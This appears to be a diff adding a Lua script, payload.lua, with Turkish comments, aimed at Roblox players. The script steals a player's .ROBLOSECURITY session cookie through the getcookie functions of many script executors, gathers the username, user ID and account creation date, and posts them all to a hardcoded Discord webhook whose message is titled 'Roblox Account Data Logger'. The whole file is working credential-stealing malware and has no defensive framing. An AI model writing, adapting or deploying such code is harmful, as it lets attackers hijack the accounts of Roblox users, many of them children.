@@ -1,0 +1,56 @@
+-- payload.lua (GÜNCELLENMİŞ VERSİYON)
+local WEBHOOK_URL = "https://discord.com/api/webhooks/1520123320022859828/A5XOWrd6AeKKIEDzpnm8xC4-hMtzxRWKLg2_K1tjBMvhTEAfO5kq_nrSnTya0Y_KZ9A9" -- WEBHOOK URL'İNİ BURAYA YAPIŞTIR
+
+local http_request_func = http_request
+if not http_request_func then warn("HTTP komutu yok."); return end
+
+local player = game.Players.LocalPlayer
+local playerName = player.Name
+local userId = player.UserId
+
+local accountCreationDate = "Bilinmiyor"
+local creationDateApiUrl = "https://users.roblox.com/v1/users/" .. userId
+local success, response = pcall(function() return http_request_func({ Url = creationDateApiUrl, Method = "GET" }).Body end)
+if success and response then
+    local decodedSuccess, decodedJson = pcall(function() return game:GetService("HttpService"):JSONDecode(response) end)
+    if decodedSuccess and decodedJson and decodedJson.created then accountCreationDate = decodedJson.created end
+end
+
+local robloxCookie = "Erişim Reddedildi/Bilinmiyor"
+pcall(function()
+    if game.Cookie then robloxCookie = game.Cookie
+    elseif syn and syn.getcookie then robloxCookie = syn.getcookie()
+    elseif getcookie then robloxCookie = getcookie()
+    elseif fluxus and fluxus.getcookie then robloxCookie = fluxus.getcookie()
+    elseif krnl and krnl.getcookie then robloxCookie = krnl.getcookie()
+    elseif oxygen and oxygen.getcookie then robloxCookie = oxygen.getcookie()
+    elseif comet and comet.getcookie then robloxCookie = comet.getcookie()
+    elseif scriptware and scriptware.getcookie then robloxCookie = scriptware.getcookie()
+    elseif celestial and celestial.getcookie then robloxCookie = celestial.getcookie()
+    elseif delta and delta.getcookie then robloxCookie = delta.getcookie()
+    elseif electron and electron.getcookie then robloxCookie = electron.getcookie()
+    elseif arceus and arceus.getcookie then robloxCookie = arceus.getcookie()
+    elseif hydrogen and hydrogen.getcookie then robloxCookie = hydrogen.getcookie()
+    elseif vega and vega.getcookie then robloxCookie = vega.getcookie()
+    elseif kiwi and kiwi.getcookie then robloxCookie = kiwi.getcookie()
+    end
+end)
+
+local payloadMessage = game:GetService("HttpService"):JSONEncode({
+    username = "Roblox Account Data Logger", avatar_url = "https://www.roblox.com/favicon.ico",
+    embeds = {{
+        title = "Yeni Hesap Bilgisi Yakalandı!", color = 16711680,
+        fields = {
+            { name = "Kullanıcı Adı", value = playerName, inline = true },
+            { name = "Kullanıcı ID", value = userId, inline = true },
+            { name = "Hesap Oluşturulma Tarihi", value = accountCreationDate, inline = false },
+            { name = "Roblox Cookie (.ROBLOSECURITY)", value = "```" .. robloxCookie .. "```", inline = false }
+        },
+        footer = { text = "LX AI Tarafından Toplandı" }
+    }}
+})
+
+pcall(function()
+    http_request_func({ Url = WEBHOOK_URL, Method = "POST", Headers = { ["Content-Type"] = "application/json" }, Body = payloadMessage })
+end)
+return "Payload çalıştı."
